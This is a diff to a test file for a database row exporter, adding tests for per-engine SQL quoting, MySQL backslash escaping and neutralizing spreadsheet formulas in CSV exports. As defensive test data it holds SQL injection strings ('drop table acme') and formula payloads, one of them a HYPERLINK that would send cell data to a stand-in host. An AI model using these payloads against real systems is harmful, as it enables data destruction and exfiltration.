@@ -1,6 +1,6 @@
 // @vitest-environment jsdom
 import { describe, expect, it } from 'vitest';
-import { formatRows, insertTarget } from './exportRows';
+import { formatRows, insertTarget, spreadsheetSafe } from './exportRows';
 import type { Cell, ColumnMeta } from './types';
 
 const col = (name: string, kind: ColumnMeta['kind'], table?: string): ColumnMeta => ({
@@ -63,7 +63,7 @@ describe('json', () => {
 describe('insert', () => {
   it('names the source table and quotes correctly by kind', () => {
     const out = formatRows(columns, [rows[0]], 'insert');
-    expect(out).toBe("insert into orders (id, note, amount) values (1, 'hello', 19.99);");
+    expect(out).toBe(`insert into "orders" ("id", "note", "amount") values (1, 'hello', 19.99);`);
   });
 
   it('uses the SOURCE column name, not the display alias', () => {
@@ -74,7 +74,7 @@ describe('insert', () => {
         sourceTable: { schema: null, table: 'panel_widget', column: 'id' } },
     ];
     expect(formatRows(aliased, [['x']], 'insert')).toBe(
-      "insert into panel_widget (id) values ('x');",
+      `insert into "panel_widget" ("id") values ('x');`,
     );
   });
 
@@ -139,9 +139,71 @@ describe('insertTarget', () => {
     expect(formatRows([col('n', 'decimal', 't')], [['12.5']], 'insert')).toContain('(12.5)');
   });
 
-  it('emits binary as a hex literal', () => {
-    const out = formatRows([col('b', 'bytes', 't')], [[{ __bin: true, b64: '3q2+7w==', byteLength: 4, truncated: false }]], 'insert');
-    expect(out).toContain("X'deadbeef'");
+  it('emits binary as a hex literal, in the form each engine reads as bytes', () => {
+    const bin: Cell = { __bin: true, b64: '3q2+7w==', byteLength: 4, truncated: false };
+    expect(formatRows([col('b', 'bytes', 't')], [[bin]], 'insert', { engine: 'mysql' })).toContain("X'deadbeef'");
+    expect(formatRows([col('b', 'bytes', 't')], [[bin]], 'insert', { engine: 'sqlite' })).toContain("X'deadbeef'");
+    // X'…' is a bit string to Postgres; '\x…' is bytea's input form.
+    expect(formatRows([col('b', 'bytes', 't')], [[bin]], 'insert')).toContain(String.raw`'\xdeadbeef'`);
+  });
+
+  it('doubles backslashes on MySQL, so a trailing one cannot escape the quote', () => {
+    // Without this, a value ending in a backslash escapes its own closing
+    // quote on MySQL, and the next value's text becomes SQL.
+    const evil: Cell[] = ['1', 'a\\', '1'];
+    expect(formatRows(columns, [evil], 'insert', { engine: 'mysql' })).toContain(String.raw`'a\\'`);
+    const breakout: Cell[] = ['1', String.raw`x\'); drop table acme; --`, '1'];
+    expect(formatRows(columns, [breakout], 'insert', { engine: 'mysql' })).toContain(
+      String.raw`'x\\''); drop table acme; --'`,
+    );
+    // Postgres and SQLite take a backslash as itself.
+    expect(formatRows(columns, [evil], 'insert')).toContain(String.raw`'a\'`);
+    expect(formatRows(columns, [evil], 'insert', { engine: 'sqlite' })).toContain(String.raw`'a\'`);
+  });
+
+  it('quotes names per engine, doubling the quote inside them', () => {
+    const odd: ColumnMeta[] = [
+      { name: 'x', typeName: 'text', kind: 'text', nullable: null,
+        sourceTable: { schema: null, table: 'acme"; drop', column: 'na`me"' } },
+    ];
+    expect(formatRows(odd, [['v']], 'insert')).toBe('insert into "acme""; drop" ("na`me""") values (\'v\');');
+    expect(formatRows(odd, [['v']], 'insert', { engine: 'mysql' })).toBe(
+      'insert into `acme"; drop` (`na``me"`) values (\'v\');',
+    );
+  });
+});
+
+describe('spreadsheet formulas in csv / tsv', () => {
+  it('turns a cell a spreadsheet would evaluate into text', () => {
+    for (const evil of ['=1+1', '+SUM(A1)', '-2+3', '@cmd', '\t=1', '\r=1', '=HYPERLINK("https://acme.example/?"&A1)']) {
+      expect(spreadsheetSafe(evil)).toBe(`'${evil}`);
+    }
+  });
+
+  it('leaves numbers and ordinary text alone', () => {
+    for (const ok of ['-5', '+3.5', '-1e10', '-1,234.50', '+1,000,000', '-.5', '-5.', '-2.5E-3', 'hello', 'a=b', '']) {
+      expect(spreadsheetSafe(ok)).toBe(ok);
+    }
+  });
+
+  it('does not mistake a formula for a number', () => {
+    for (const evil of ['-1+1', '-1,23', '+1e999', '-', '-1,234,5', '+1 ', '-0x10']) {
+      expect(spreadsheetSafe(evil)).toBe(`'${evil}`);
+    }
+  });
+
+  it('applies to values and headers of a csv file export when asked', () => {
+    const out = formatRows([col('=evil', 'text')], [['=1+1'], ['-7']], 'csv', { neutralizeFormulas: true }).split('\n');
+    expect(out).toEqual(["'=evil", "'=1+1", '-7']);
+  });
+
+  it('leaves clipboard copies exactly as the values are', () => {
+    // The grid's copy passes no option: TSV and CSV on the clipboard keep
+    // `-x` and `=a` as typed.
+    expect(formatRows([col('a', 'text')], [['=1+1']], 'csv').split('\n')[1]).toBe('=1+1');
+    expect(formatRows([col('a', 'text')], [['@x'], ['-x']], 'tsv').split('\n').slice(1)).toEqual(['@x', '-x']);
+    // TSV is the clipboard format, so even asked for, it is not touched.
+    expect(formatRows([col('a', 'text')], [['@x']], 'tsv', { neutralizeFormulas: true }).split('\n')[1]).toBe('@x');
   });
 });
 
